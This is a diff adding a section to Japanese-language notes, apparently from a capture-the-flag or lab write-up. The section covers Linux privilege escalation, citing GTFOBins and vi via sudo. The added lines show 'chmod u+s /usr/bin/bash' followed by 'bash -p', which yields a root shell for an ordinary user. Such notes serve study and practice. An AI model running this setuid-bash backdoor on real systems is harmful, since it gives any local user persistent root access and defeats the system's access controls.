@@ -246,3 +246,15 @@ less -r /dev/shm/linpeas.txt #Read with colors
 ### viの権限昇格
 [viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
 [GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
+
+### bashのセットUIDビット
+
+```
+chmod u+s /usr/bin/bash
+```
+
+-pオプションをつけることで、bashの所有者rootとしてログインできる。
+```victim
+sau@pc:~$ bash -p
+bash-5.0# 
+```
